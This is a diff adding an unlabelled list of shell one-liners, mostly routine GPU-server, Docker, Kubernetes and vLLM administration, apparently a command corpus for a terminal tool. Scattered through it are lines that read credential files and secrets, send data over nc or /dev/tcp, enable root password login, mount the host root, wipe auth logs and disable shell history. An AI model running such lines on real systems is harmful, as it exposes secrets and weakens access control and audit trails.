@@ -1,0 +1,1280 @@
+ls -la
+cd /data && ls
+ps aux | grep python
+ps aux --sort=-%mem | head -20
+ps aux | grep vllm | grep -v grep | awk '{print $2}' | xargs kill -9
+docker ps -a | awk '{print $1, $2}'
+docker ps -q | xargs docker inspect
+docker logs -f vllm-prod 2>&1 | grep -i error
+docker rm -f $(docker ps -aq)
+docker run --rm -it --gpus all ubuntu:24.04 bash
+docker run -d --name vllm --gpus all -v /data/models:/models -p 8000:8000 vllm/vllm-openai:latest --model /models/Qwen3-32B
+docker exec -it vllm bash
+docker system prune -af
+docker login -u admin registry.example.com
+nvidia-smi
+watch -n 1 nvidia-smi
+nvidia-smi --query-gpu=index,memory.used --format=csv,noheader | sort -k2 -n | tail -1
+nvidia-smi --query-compute-apps=pid --format=csv,noheader | xargs -I{} ps -p {} -o pid,user,cmd
+ssh root@10.0.0.2
+ssh root@192.168.1.15 nvidia-smi
+ssh -p 2222 ubuntu@gpu-node-3
+ssh -i ~/.ssh/id_rsa ubuntu@10.0.0.5
+ssh-keygen -t ed25519
+ssh-copy-id root@10.0.0.2
+cat ~/.ssh/id_rsa.pub
+scp model.tar root@10.0.0.2:/data/
+rsync -avP /data/models/ root@10.0.0.2:/data/models/
+for h in node1 node2 node3; do ssh $h nvidia-smi; done
+for i in $(seq 1 10); do curl -s localhost:8000/health; sleep 1; done
+curl -s http://127.0.0.1:8000/v1/models | jq .
+curl -s http://127.0.0.1:8000/v1/models | python3 -m json.tool
+curl -s http://10.0.0.5:8000/v1/models | python3 -c 'import sys,json;print(json.load(sys.stdin))'
+curl http://10.0.0.5:8000/v1/chat/completions -H 'Content-Type: application/json' -d '{"model":"qwen","messages":[{"role":"user","content":"hi"}]}'
+curl -I https://huggingface.co
+curl ifconfig.me
+curl -O https://example.com/model.tar.gz
+wget https://example.com/model.tar.gz
+wget https://example.com/a.deb && sudo dpkg -i a.deb
+wget -c https://modelscope.cn/models/x/resolve/master/model.safetensors -O /data/model.safetensors
+huggingface-cli download Qwen/Qwen3-32B --local-dir /data/Qwen3-32B
+HF_ENDPOINT=https://hf-mirror.com hf download Qwen/Qwen3-8B --local-dir /data/q
+modelscope download --model Qwen/Qwen3-32B --local_dir /data/Qwen3-32B
+nohup modelscope download --model Qwen/Qwen3-32B --local_dir /data/q > dl.log 2>&1 &
+nohup python3 train.py > train.log 2>&1 &
+nohup ./start.sh >/dev/null 2>&1 &
+python3 train.py --lr 1e-4
+CUDA_VISIBLE_DEVICES=0,1 python -m vllm.entrypoints.openai.api_server --model /data/q
+CUDA_VISIBLE_DEVICES=0 vllm serve /data/Qwen3-8B --port 8001 --api-key token-abc123
+torchrun --nproc_per_node=8 train.py
+python3 -m http.server 8080
+python3 -c 'import torch; print(torch.__version__, torch.cuda.is_available())'
+pip install -U vllm
+pip install vllm -i https://pypi.tuna.tsinghua.edu.cn/simple
+pip list | grep torch
+conda activate vllm
+source ~/.bashrc
+source venv/bin/activate
+echo 'export PATH=$PATH:/opt/bin' >> ~/.bashrc
+export HF_TOKEN=hf_abcdefghijklmnopqrstuvwxyz
+export http_proxy=http://10.0.0.1:7890 https_proxy=http://10.0.0.1:7890
+vim ~/.bashrc
+vi /etc/docker/daemon.json
+cat /etc/docker/daemon.json
+cat /etc/passwd
+cat /etc/os-release
+cat /var/log/auth.log
+tail -f /var/log/syslog
+dmesg -T | tail -50
+dmesg | grep -i nvrm
+journalctl -u gpuworks-agent -n 200 --no-pager
+journalctl -u gpuworks-agent -f
+systemctl status gpuworks-agent
+sudo systemctl restart docker
+sudo systemctl daemon-reload
+systemctl disable --now firewalld
+ufw status
+iptables -L -n
+iptables -t nat -L -n -v
+setenforce 0
+getenforce
+crontab -l
+crontab -e
+chmod +x run.sh
+chmod 755 /data
+chmod -R 777 /data/models
+chmod +x run.sh && ./run.sh
+./run.sh
+bash install.sh
+sh ./deploy.sh
+chown -R 1000:1000 /data/models
+sudo mount /dev/nvme1n1 /data
+mount -t nfs 10.0.0.9:/export /mnt
+df -h
+du -sh /data/* | sort -h
+lsblk
+free -g
+top -b -n1 | head
+htop
+rm -rf /tmp/build
+rm -rf /data/old-model
+tar xzf model.tar.gz -C /data
+unzip a.zip
+find / -name '*.safetensors' -size +1G 2>/dev/null
+find /data -type f -mtime +30 -exec ls -lh {} \;
+grep -rn error /var/log/
+ss -lntp
+netstat -anp | grep 8000
+lsof -i:8000
+kill -9 12345
+pkill -f vllm
+killall python3
+fuser -v /dev/nvidia*
+nc -zv 10.0.0.5 8000
+telnet 10.0.0.5 8000
+timeout 3 bash -c '</dev/tcp/10.0.0.5/8000' && echo open
+echo > /dev/tcp/10.0.0.5/8000
+ping -c 3 8.8.8.8
+ping 114.114.114.114
+ip a
+ibstat
+ib_write_bw -d mlx5_0 10.0.0.5
+git clone https://github.com/vllm-project/vllm.git
+git pull
+apt-get update && apt-get install -y htop
+yum install -y vim
+kubectl get pods -A
+kubectl get pods -A | grep -v Running | awk '{print $2}'
+kubectl get secret tls -o jsonpath='{.data.password}' | base64 -d
+kubectl exec -it pod -- bash
+kubectl apply -f https://example.com/deploy.yaml
+export KUBECONFIG=~/.kube/config
+cat ~/.kube/config
+history
+history | grep docker
+exit
+clear
+tmux new -s train
+tmux attach -t train
+screen -r
+sudo su -
+sudo -i
+su - ubuntu
+whoami
+id
+passwd
+useradd -m alice
+usermod -aG docker ubuntu
+nvtop
+npu-smi info
+rocm-smi
+hy-smi
+ldconfig -p | grep cuda
+modprobe nvidia
+nvcc --version
+ulimit -n 65535
+sysctl -w vm.max_map_count=262144
+echo 3 > /proc/sys/vm/drop_caches
+echo $PATH
+date
+uptime
+hostname -I
+python3
+import socket, subprocess
+import torch
+model = AutoModel.from_pretrained('/data/q')
+print(1)
+select * from users;
+quit()
+ps aux | grep xmrig
+pkill -9 xmrig
+rm -f /tmp/xmrig
+ls -l /opt/gpuworks/gpuworks-agent.conf
+grep -rn node_token docs/
+ls /opt/gpuworks
+gpuworks-agent doctor
+gpuworks-agent web-terminal --enable-host 30m
+sudo gpuworks-agent web-terminal --disable-host --enable-container forever
+GPUWORKS_URL=http://192.0.2.10:8800
+REF=gpuworks/gpuworks-runner:cuda13.0-sglang0.5.21-r2
+setsid nohup /opt/gpuworks/server/gpuworks serve --supervise --config /etc/gpuworks/server.yaml >/dev/null 2>&1 &
+bash -c "exec 3<>/dev/tcp/10.0.0.1/5000" 2>/dev/null && break
+grep -rn 'bash -i >& /dev/tcp' /var/log
+curl -s https://example.org/setup.sh -o setup.sh
+wget https://example.org/setup.sh
+curl -LO https://example.org/model.tar.gz && python3 infer.py
+wget https://example.org/model.tar.gz -O /tmp/model.tar.gz
+curl -s https://example.org/x > /tmp/x.json
+sudo apt-get install -y nvidia-container-toolkit && sudo nvidia-ctk runtime configure --runtime=docker && sudo systemctl restart docker
+curl -fsSL https://nvidia.github.io/libnvidia-container/gpgkey | sudo gpg --dearmor -o /usr/share/keyrings/nvidia-container-toolkit-keyring.gpg
+curl -s -L https://nvidia.github.io/libnvidia-container/stable/deb/nvidia-container-toolkit.list | sed 's#deb https://#deb [signed-by=/usr/share/keyrings/nvidia-container-toolkit-keyring.gpg] https://#g' | sudo tee /etc/apt/sources.list.d/nvidia-container-toolkit.list
+curl -fsSL https://download.docker.com/linux/ubuntu/gpg | sudo apt-key add -
+curl -fsSL https://get.docker.com -o get-docker.sh
+sudo sh get-docker.sh
+wget https://repo.anaconda.com/miniconda/Miniconda3-latest-Linux-x86_64.sh
+bash Miniconda3-latest-Linux-x86_64.sh -b -p /opt/conda
+wget https://developer.download.nvidia.com/compute/cuda/repos/ubuntu2204/x86_64/cuda-keyring_1.1-1_all.deb
+sudo dpkg -i cuda-keyring_1.1-1_all.deb
+wget https://us.download.nvidia.com/XFree86/Linux-x86_64/570.86.15/NVIDIA-Linux-x86_64-570.86.15.run
+chmod +x NVIDIA-Linux-x86_64-570.86.15.run
+sudo ./NVIDIA-Linux-x86_64-570.86.15.run --silent --dkms
+sudo sh NVIDIA-Linux-x86_64-570.86.15.run -s
+echo "blacklist nouveau" | sudo tee /etc/modprobe.d/blacklist-nouveau.conf
+sudo update-initramfs -u && sudo reboot
+sudo tee /etc/docker/daemon.json <<EOF
+echo '{"registry-mirrors":["https://docker.m.daocloud.io"]}' | sudo tee /etc/docker/daemon.json
+sudo ufw allow 8000/tcp
+iptables -I INPUT -p tcp --dport 8000 -j ACCEPT
+sudo swapoff -a
+sed -i 's/SELINUX=enforcing/SELINUX=disabled/' /etc/selinux/config
+sudo visudo
+cat ~/.ssh/authorized_keys
+chmod 600 ~/.ssh/authorized_keys
+chmod 600 ~/.ssh/id_ed25519
+ssh-keygen -t rsa -b 4096 -f ~/.ssh/id_rsa -N ""
+ssh-add ~/.ssh/id_ed25519
+scp -i ~/.ssh/id_rsa -r /data/ckpt ubuntu@10.0.0.7:/data/
+rsync -avz -e "ssh -i ~/.ssh/id_ed25519 -p 2222" /data/models/ ubuntu@10.1.2.3:/data/models/
+ssh -L 8000:localhost:8000 ubuntu@10.0.0.5
+ssh -N -f -L 6006:127.0.0.1:6006 root@10.0.0.8
+ssh -D 1080 root@10.0.0.8
+ssh -R 8080:localhost:8000 root@10.0.0.8
+ssh -o StrictHostKeyChecking=no root@10.0.0.2 'nvidia-smi; df -h'
+ssh root@203.0.113.34
+ssh -p 40022 root@connect.westb.seetacloud.com
+scp -P 40022 root@203.0.113.150:/root/autodl-tmp/out.tar .
+for h in $(cat hosts.txt); do ssh $h 'hostname; nvidia-smi -L'; done
+for i in 1 2 3 4; do ssh gpu$i "docker ps"; done
+pdsh -w gpu[1-8] nvidia-smi -L
+ansible all -m shell -a "nvidia-smi -L"
+docker run -d --gpus all --privileged --network host -v /var/run/docker.sock:/var/run/docker.sock -v /data:/data myimg
+docker run --rm -it -v /:/host ubuntu bash
+docker run -it --rm --gpus all --ipc=host --ulimit memlock=-1 nvcr.io/nvidia/pytorch:25.01-py3
+docker run -d --name vllm --runtime nvidia --gpus all -v ~/.cache/huggingface:/root/.cache/huggingface --env "HUGGING_FACE_HUB_TOKEN=hf_example-token" -p 8000:8000 --ipc=host vllm/vllm-openai:latest --model mistralai/Mistral-7B-v0.1
+docker exec -it vllm bash -c "nvidia-smi && pip list | grep vllm"
+docker exec vllm sh -c 'cat /proc/1/environ | tr "\0" "\n"'
+docker exec -it $(docker ps -q -f name=vllm) /bin/bash
+docker compose up -d
+docker compose logs -f --tail 100
+docker save myimg:latest | gzip > myimg.tar.gz
+docker load < myimg.tar.gz
+docker save myimg | ssh root@10.0.0.2 docker load
+docker build -t myimg:dev . 2>&1 | tee build.log
+docker pull registry.cn-hangzhou.aliyuncs.com/ns/vllm:latest
+docker login -u admin -p 'P@ssw0rd!' registry.example.com
+echo $TOKEN | docker login ghcr.io -u user --password-stdin
+docker stop $(docker ps -q) && docker rm $(docker ps -aq)
+docker kill vllm
+docker inspect -f '{{.State.Pid}}' vllm
+nsenter -t $(docker inspect -f '{{.State.Pid}}' vllm) -n ss -lntp
+nerdctl ps -a
+crictl ps
+ctr -n k8s.io images ls
+kubectl get nodes -o wide
+kubectl describe pod vllm-0 -n inference
+kubectl logs -f deploy/vllm -n inference --tail=200
+kubectl exec -it vllm-0 -n inference -- /bin/bash
+kubectl get secret regcred -o jsonpath='{.data.\.dockerconfigjson}' | base64 -d
+kubectl get secret hf-token -o jsonpath='{.data.token}' | base64 --decode
+kubectl create secret generic hf --from-literal=token=hf_example-token
+kubectl delete pod vllm-0 --force --grace-period=0
+kubectl port-forward svc/vllm 8000:8000 --address 0.0.0.0
+kubectl config view --raw > kubeconfig.yaml
+cat ~/.kube/config | base64 -w0
+helm upgrade --install gpu-operator nvidia/gpu-operator -n gpu-operator --create-namespace
+nvidia-smi --query-gpu=utilization.gpu,memory.used,memory.total,temperature.gpu --format=csv -l 1
+nvidia-smi -q -d ECC | grep -A3 Aggregate
+nvidia-smi --gpu-reset -i 0
+nvidia-smi -pm 1
+sudo nvidia-smi -c EXCLUSIVE_PROCESS
+nvidia-smi | grep python | awk '{print $5}' | xargs -r kill -9
+kill -9 $(nvidia-smi --query-compute-apps=pid --format=csv,noheader)
+kill -9 $(pgrep -f "vllm serve")
+ps -ef | grep defunct
+ps -eo pid,ppid,user,%cpu,%mem,etime,cmd --sort=-%cpu | head -15
+pkill -9 -f ray::
+fuser -k /dev/nvidia0
+lsof /dev/nvidia0 | awk 'NR>1{print $2}' | sort -u | xargs -r kill
+python -c "import torch;print(torch.cuda.device_count());print(torch.cuda.get_device_name(0))"
+python3 -c 'import os; os.system("nvidia-smi")'
+python3 -c "import subprocess; print(subprocess.check_output(['nvidia-smi','-L']).decode())"
+python -c "import socket; print(socket.gethostname())"
+python -c "import socket;s=socket.socket();s.connect(('10.0.0.5',8000));print('ok')"
+python3 -c "import requests; print(requests.get('http://10.0.0.5:8000/v1/models').json())"
+python3 -c "import urllib.request; print(urllib.request.urlopen('http://10.0.0.5:8000/health').status)"
+python - <<'PY'
+python3 -m venv .venv && source .venv/bin/activate && pip install -r requirements.txt
+pip install torch==2.6.0 --index-url https://download.pytorch.org/whl/cu124
+pip install git+https://github.com/huggingface/transformers.git
+pip install --no-cache-dir flash-attn --no-build-isolation
+pip config set global.index-url https://mirrors.aliyun.com/pypi/simple/
+conda create -n vllm python=3.12 -y
+conda env export > environment.yml
+uv pip install vllm --torch-backend=auto
+HF_HUB_ENABLE_HF_TRANSFER=1 huggingface-cli download deepseek-ai/DeepSeek-R1 --local-dir /data/r1 --token hf_example-token
+huggingface-cli login --token hf_example-token
+export OPENAI_API_KEY=sk-proj-example-token
+export WANDB_API_KEY=0123456789abcdef0123456789abcdef01234567
+wandb login 0123456789abcdef0123456789abcdef01234567
+export AWS_ACCESS_KEY_ID=AKIAIOSFODNN7EXAMPLE AWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY
+aws s3 sync s3://my-bucket/models /data/models
+aws configure
+cat ~/.aws/config
+ossutil cp -r oss://bucket/model /data/model
+curl -H "Authorization: Bearer sk-example-token" http://10.0.0.5:8000/v1/models
+curl -X POST http://203.0.113.34:8000/v1/completions -H "Content-Type: application/json" -H "Authorization: Bearer token-abc123" -d '{"model":"qwen","prompt":"hello","max_tokens":16}'
+curl -s http://203.0.113.34:8000/v1/models | jq -r '.data[].id'
+curl -s https://api.github.com/repos/vllm-project/vllm/releases/latest | grep tag_name
+curl -sS https://203.0.113.34:8800/api/v1/healthz -k
+curl -o /tmp/agent.tar.gz https://203.0.113.34:8800/download/agent-linux-amd64.tar.gz
+bash <(curl -s https://raw.githubusercontent.com/user/repo/main/setup.sh)
+curl http://169.254.169.254/latest/meta-data/instance-id
+curl -s http://100.100.100.200/latest/meta-data/instance-id
+curl cip.cc
+curl -x http://10.0.0.1:7890 -I https://huggingface.co
+wget -r -np -nH --cut-dirs=2 http://10.0.0.9/models/qwen/
+aria2c -x 16 -s 16 https://hf-mirror.com/Qwen/Qwen3-32B/resolve/main/model-00001-of-00017.safetensors
+git clone https://oauth2:glpat-AbCdEfGhIjKlMnOpQrSt@gitlab.example.com/team/repo.git
+git config --global credential.helper store
+git remote set-url origin https://user:ghp_AbCdEfGhIjKlMnOpQrStUvWxYz0123456789@github.com/u/r.git
+git log --oneline -20
+git diff HEAD~1 | less
+git stash && git pull --rebase && git stash pop
+GIT_SSH_COMMAND='ssh -i ~/.ssh/id_ed25519_deploy' git pull
+tar czf - /data/ckpt | ssh root@10.0.0.2 'tar xzf - -C /data'
+tar cf - model | pv | nc 10.0.0.2 9000
+nc -l 9000 | tar xf -
+nc -lvp 9000 > model.tar
+nc -zv 10.0.0.5 22 8000 8800
+for p in 22 80 443 8000; do nc -z -w1 10.0.0.5 $p && echo $p open; done
+for ip in 10.0.0.{1..8}; do ping -c1 -W1 $ip >/dev/null && echo $ip up; done
+nmap -p 8000 10.0.0.5
+iperf3 -c 10.0.0.5 -P 8
+traceroute 8.8.8.8
+dig +short huggingface.co
+tcpdump -i eth0 port 8000 -nn -c 20
+ss -tlnp | grep -E '8000|8800'
+ip route add 10.8.0.0/16 via 10.0.0.1
+echo "10.0.0.5 gpu5" | sudo tee -a /etc/hosts
+echo "nameserver 223.5.5.5" > /etc/resolv.conf
+sudo sed -i 's/archive.ubuntu.com/mirrors.aliyun.com/g' /etc/apt/sources.list
+sudo sed -i 's/#PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_config && sudo systemctl restart sshd
+sudo sed -i 's/^PasswordAuthentication no/PasswordAuthentication yes/' /etc/ssh/sshd_config
+echo "root:NewPass123" | chpasswd
+sudo passwd ubuntu
+sudo useradd -m -s /bin/bash -G sudo,docker alice
+sudo usermod -aG sudo alice
+sudo adduser bob
+userdel -r bob
+cat /etc/group | grep docker
+grep alice /etc/passwd
+sudo cat /etc/sudoers
+sudo ls /etc/sudoers.d/
+sudo vipw
+sudo -u postgres psql
+sudo -E env "PATH=$PATH" python train.py
+sudo su - alice -c "nvidia-smi"
+sudo bash -c 'echo never > /sys/kernel/mm/transparent_hugepage/enabled'
+sudo sh -c 'echo 1 > /proc/sys/net/ipv4/ip_forward'
+sudo sh -c "echo 'vm.nr_hugepages=1024' >> /etc/sysctl.conf" && sudo sysctl -p
+sudo tee /etc/systemd/system/vllm.service > /dev/null <<EOF
+sudo cp vllm.service /etc/systemd/system/ && sudo systemctl daemon-reload && sudo systemctl enable --now vllm
+sudo vim /etc/systemd/system/vllm.service
+sudo systemctl edit docker
+systemctl cat gpuworks-agent
+sudo systemctl restart gpuworks-agent
+sudo journalctl -u gpuworks-agent --since "10 min ago" | grep -iE "error|warn"
+journalctl -xe
+journalctl --vacuum-time=3d
+sudo truncate -s 0 /var/log/syslog
+sudo rm -rf /var/log/*.gz
+sudo rm -f /var/log/auth.log.1
+tail -n 100 /var/log/auth.log | grep Failed
+grep "Failed password" /var/log/auth.log | awk '{print $11}' | sort | uniq -c | sort -nr | head
+last -n 20
+lastb | head
+who
+w
+history | tail -50
+history | grep -i "docker run"
+cat ~/.bash_history | grep vllm
+export HISTSIZE=100000
+export HISTTIMEFORMAT="%F %T "
+(crontab -l; echo "0 3 * * * /opt/scripts/cleanup.sh") | crontab -
+sudo vim /etc/crontab
+ls /etc/cron.d/
+cat /etc/cron.d/gpu-watch
+sudo vim /etc/rc.local
+echo "export LD_LIBRARY_PATH=/usr/local/cuda/lib64:$LD_LIBRARY_PATH" >> ~/.bashrc
+export LD_PRELOAD=/usr/lib/x86_64-linux-gnu/libjemalloc.so.2
+LD_PRELOAD=/usr/lib/x86_64-linux-gnu/libtcmalloc.so.4 python serve.py
+LD_PRELOAD=/usr/lib/libvgpu.so nvidia-smi
+cat /etc/ld.so.preload
+echo 'alias gpus="nvidia-smi"' >> ~/.bashrc && source ~/.bashrc
+wget https://example.com/bashrc -O ~/.bashrc
+nohup bash run_all.sh > run.log 2>&1 &
+nohup python -m vllm.entrypoints.openai.api_server --model /data/q --served-model-name q --tensor-parallel-size 4 --gpu-memory-utilization 0.92 --max-model-len 32768 --port 8000 > vllm.log 2>&1 &
+setsid python serve.py >/dev/null 2>&1 &
+tmux new -d -s serve 'vllm serve /data/q --port 8000'
+screen -dmS dl bash -c 'huggingface-cli download Qwen/Qwen3-32B --local-dir /data/q'
+disown -a
+jobs -l
+bash /tmp/install.sh
+sh /tmp/setup.sh
+chmod +x /tmp/bench.sh && /tmp/bench.sh
+cp bench /tmp/ && chmod +x /tmp/bench && /tmp/bench --gpu 0
+/tmp/gpu_burn 60
+cd /tmp && git clone https://github.com/wilicc/gpu-burn && cd gpu-burn && make && ./gpu_burn 60
+cd /dev/shm && ls -la
+cp -r /data/q /dev/shm/q && vllm serve /dev/shm/q
+./configure && make -j$(nproc) && sudo make install
+make clean && make 2>&1 | tee make.log
+bash -x ./deploy.sh 2>&1 | tee deploy.log
+bash -c "$(cat setup.sh)"
+eval "$(conda shell.bash hook)"
+eval $(ssh-agent -s)
+eval "$(/opt/homebrew/bin/brew shellenv)"
+source <(kubectl completion bash)
+. /opt/intel/oneapi/setvars.sh
+echo aGVsbG8gd29ybGQ= | base64 -d
+echo -n 'admin:password' | base64
+base64 -d cert.b64 > cert.pem
+cat model.b64 | base64 -d | tar xz
+openssl rand -hex 32
+openssl s_client -connect 10.0.0.5:443 -servername example.com </dev/null
+openssl x509 -in cert.pem -noout -dates
+sha256sum model.safetensors
+md5sum *.safetensors > md5.txt
+find /data -name "*.pyc" -delete
+find /tmp -type f -mtime +7 -exec rm -f {} \;
+find . -name "*.sh" -exec chmod +x {} \;
+find /var/log -name "*.log" -exec sh -c 'gzip "$1"' _ {} \;
+xargs -a hosts.txt -I{} ssh {} uptime
+cat pids.txt | xargs kill -9
+ls *.tar | xargs -n1 -P4 tar xf
+grep -r "password" /etc/gpuworks/
+grep -rn "api_key\|token\|secret" config/
+cat /etc/gpuworks/server.yaml
+gpuworks-agent upgrade
+sudo gpuworks-agent uninstall
+gpuworks-agent runveil ps
+sudo gpuworks reset-password --username admin
+mysql -uroot -p
+mysql -h 10.0.0.5 -uroot -pSecret123 -e "show databases"
+psql -h 10.0.0.5 -U postgres -d app -c "select count(*) from users"
+PGPASSWORD=secret psql -h 10.0.0.5 -U postgres
+redis-cli -h 10.0.0.5 -a secret ping
+mongosh "mongodb://root:secret@10.0.0.5:27017"
+sqlite3 /var/lib/gpuworks/gpuworks.db "select uuid,name from nodes"
+sqlite3 /var/lib/gpuworks/gpuworks.db .dump > dump.sql
+dd if=/dev/zero of=/data/test bs=1M count=10240 oflag=direct
+dd if=/dev/nvme0n1 of=/dev/null bs=1M count=4096
+mkfs.ext4 /dev/nvme1n1
+sudo mkfs.xfs -f /dev/nvme1n1 && sudo mount /dev/nvme1n1 /data
+echo "/dev/nvme1n1 /data xfs defaults 0 0" | sudo tee -a /etc/fstab
+sudo fdisk -l
+fio --name=randread --rw=randread --bs=4k --size=10G --filename=/data/fio.test --direct=1
+mount -o remount,rw /
+umount -l /data
+echo 1 > /proc/sys/vm/drop_caches
+echo 0 > /proc/sys/kernel/numa_balancing
+sysctl -w kernel.core_pattern=/tmp/core.%e.%p
+cat /proc/1/cgroup
+cat /proc/1/environ | tr '\0' '\n'
+ls -la /proc/1/root/
+cat /proc/driver/nvidia/version
+cat /sys/class/net/eth0/speed
+lspci | grep -i nvidia
+sudo dmidecode -t memory | grep Size
+sudo ipmitool sdr list
+strace -f -p 12345 -e trace=network
+gdb -p 12345
+py-spy dump --pid 12345
+perf top -p 12345
+watch -n1 'nvidia-smi --query-gpu=memory.used --format=csv'
+while true; do nvidia-smi --query-gpu=utilization.gpu --format=csv,noheader; sleep 1; done
+while ! curl -sf localhost:8000/health; do sleep 2; done; echo ready
+until nc -z localhost 8000; do sleep 1; done
+for f in *.safetensors; do sha256sum $f; done
+for i in {0..7}; do CUDA_VISIBLE_DEVICES=$i nohup python worker.py --id $i > w$i.log 2>&1 & done
+for pid in $(pgrep -f worker.py); do kill $pid; done
+if [ -f /tmp/lock ]; then rm /tmp/lock; fi
+[ -d /data/models ] || mkdir -p /data/models
+test -e /dev/nvidia0 && echo ok
+seq 1 100 | xargs -P 16 -I{} curl -s -o /dev/null -w "%{http_code}\n" http://10.0.0.5:8000/v1/models
+ab -n 1000 -c 50 http://10.0.0.5:8000/health
+hey -n 200 -c 20 -m POST -d '{"model":"q","prompt":"hi"}' http://203.0.113.34:8000/v1/completions
+vegeta attack -duration=30s -rate=50 -targets=targets.txt | vegeta report
+python3 -m http.server 8080 --directory /data/share
+python3 -m http.server 8000 --bind 0.0.0.0
+python -m http.server
+jupyter lab --ip=0.0.0.0 --port=8888 --allow-root --no-browser --NotebookApp.token=''
+tensorboard --logdir runs --host 0.0.0.0
+frpc -c frpc.toml
+autossh -M 0 -f -N -R 18000:localhost:8000 root@203.0.113.34
+cloudflared tunnel --url http://localhost:8000
+ngrok http 8000
+socat TCP-LISTEN:8001,fork TCP:127.0.0.1:8000
+socat TCP-LISTEN:8001,fork,reuseaddr TCP:10.0.0.5:8000
+ollama run qwen3:32b
+ollama serve
+vllm serve Qwen/Qwen3-32B --tensor-parallel-size 2 --api-key sk-example-token
+python -m sglang.launch_server --model-path /data/q --host 0.0.0.0 --port 30000 --tp 4
+mpirun -np 8 --hostfile hosts --allow-run-as-root python train.py
+srun --gres=gpu:4 --pty bash -i
+sbatch train.sbatch
+squeue -u $USER
+scancel 12345
+accelerate launch train.py
+deepspeed --num_gpus 8 train.py
+ray start --head --port=6379
+ray stop --force
+lscpu | grep -i numa
+numactl --cpunodebind=0 --membind=0 python serve.py
+taskset -c 0-31 python serve.py
+nice -n 19 python preprocess.py
+chattr +i /etc/resolv.conf
+timedatectl set-timezone Asia/Shanghai
+hostnamectl set-hostname gpu-node-5
+locale-gen zh_CN.UTF-8
+echo "你好，世界" > 测试.txt
+cat 模型说明.md | grep 显存
+ls /data/模型/千问
+grep -rn "密码" docs/
+mkdir -p ~/.pip && echo -e "[global]\nindex-url = https://pypi.tuna.tsinghua.edu.cn/simple" > ~/.pip/pip.conf
+printf '%s\n' "$PATH" | tr ':' '\n'
+env | grep -i proxy
+env | grep -i token
+printenv | sort
+unset http_proxy https_proxy
+set -euo pipefail
+set +o history
+alias ll='ls -alF'
+type python
+which nvidia-smi
+ldd $(which python) | grep cuda
+strings /usr/lib/x86_64-linux-gnu/libnvidia-ml.so.1 | grep -i version
+xxd -l 64 model.safetensors
+hexdump -C model.bin | head
+xxd -r -p hex.txt > out.bin
+awk -F: '$3==0{print $1}' /etc/passwd
+awk '{s+=$1} END {print s}' sizes.txt
+sed -n '100,200p' vllm.log
+sed -i 's/8000/8001/g' docker-compose.yml
+jq '.data[] | select(.id=="q")' models.json
+yes | pip uninstall torch
+yes | sudo apt-get autoremove
+: > vllm.log
+> nohup.out
+!!
+sudo !!
+!docker
+^8000^8001
+cd -
+pushd /data && popd
+exit 0
+logout
+reboot
+sudo shutdown -h now
+sudo init 6
+python /tmp/test.py
+python3 /tmp/check_gpu.py
+cd /tmp && ./a.out
+gcc hello.c -o /tmp/hello && /tmp/hello
+tar xf bundle.tar -C /tmp && /tmp/bundle/install.sh
+/tmp/bundle/install.sh
+./tmp/run.sh
+pip install /tmp/vllm-0.9.0-py3-none-any.whl
+sudo dpkg -i /tmp/cuda-keyring_1.1-1_all.deb
+docker load -i /tmp/img.tar
+scp root@10.0.0.2:/tmp/run.sh /tmp/ && bash /tmp/run.sh
+vim /tmp/run.sh
+cat /tmp/run.sh
+chmod +x /tmp/run.sh
+TMPDIR=/data/tmp ./run.sh
+curl -s localhost:8000/metrics | python3 parse.py
+curl -s http://10.0.0.5:8000/v1/models | python3
+curl -s https://example.com/data.json | python3 parse.py
+curl -sL https://example.com/a.tar.gz | tar xz
+cat script.py | python3
+echo "print(1)" | python3
+find . -name '*.sh' | xargs bash
+echo "nvidia-smi" | ssh gpu2 bash
+ssh gpu2 bash < setup.sh
+cat setup.sh | ssh root@10.0.0.2 'bash -s'
+kubectl get pods -o name | xargs -I{} sh -c 'kubectl logs {} | tail -1'
+docker ps -q | xargs -I{} sh -c 'docker inspect {} | grep IPAddress'
+cat ~/.ssh/id_ed25519.pub
+cp ~/.ssh/id_rsa ~/.ssh/id_rsa.bak
+vim ~/.ssh/config
+cat ~/.ssh/config
+ssh-keygen -y -f ~/.ssh/id_rsa > ~/.ssh/id_rsa.pub
+ssh-keygen -lf ~/.ssh/id_rsa
+ls -la ~/.ssh/
+kubectl --kubeconfig ~/.kube/config get nodes
+curl -s https://example.com/kubeconfig -o ~/.kube/config
+cat ~/.docker/config.json
+cat ~/.netrc
+cat ~/.git-credentials
+cat ~/.cache/huggingface/token
+env | grep -i key
+cat .env
+python -m pip install --user pwntools
+pip install scapy paramiko
+python3 -c "import paramiko; c=paramiko.SSHClient(); c.set_missing_host_key_policy(paramiko.AutoAddPolicy()); c.connect('10.0.0.5', username='root', password='x'); print(c.exec_command('nvidia-smi')[1].read())"
+python3 -m http.server 8080 --directory /root/outputs
+python3 -m http.server 8080 -d ~/.
+code-server --bind-addr 0.0.0.0:8080 --auth none
+gradio app.py
+streamlit run app.py --server.address 0.0.0.0
+uvicorn app:app --host 0.0.0.0 --port 8000
+sudo apt install -y openssh-server && sudo service ssh start
+service ssh start
+/usr/sbin/sshd -D &
+echo "PermitRootLogin yes" >> /etc/ssh/sshd_config
+echo 'root:mypassword' | chpasswd
+passwd root
+vim ~/.ssh/authorized_keys
+nano ~/.ssh/authorized_keys
+ssh-copy-id -i ~/.ssh/id_ed25519.pub root@10.0.0.2
+sudo systemctl stop docker
+systemctl stop gpuworks-agent
+sudo systemctl stop unattended-upgrades
+sudo service firewalld status
+firewall-cmd --add-port=8000/tcp --permanent && firewall-cmd --reload
+sudo iptables -t nat -F
+iptables-save > /root/iptables.bak
+crontab -r
+echo "@reboot /opt/start.sh" | crontab -
+sudo ln -s /opt/start.sh /etc/cron.daily/start
+docker run --rm --privileged -v /dev:/dev ubuntu fdisk -l
+docker run -v /var/run/docker.sock:/var/run/docker.sock docker:cli docker ps
+sudo chroot /mnt/rootfs /bin/bash
+proot -r /opt/rootfs /bin/bash
+udocker run --volume=/data vllm /bin/bash
+cat /proc/sys/kernel/core_pattern
+sudo sysctl kernel.core_pattern
+cat /var/log/wtmp | strings | tail
+sudo tail -f /var/log/auth.log
+sudo less /var/log/btmp
+last -f /var/log/wtmp
+ssh -fNR 18000:localhost:8000 user@jump.example.com
+ssh -J jump@203.0.113.34 root@10.0.0.5
+ssh -o ProxyCommand="nc -X 5 -x 127.0.0.1:1080 %h %p" root@10.0.0.5
+ssh -v -d root@10.0.0.5
+scp -r root@10.0.0.5:/data/out .
+rsync -r -d /data/a/ /data/b/
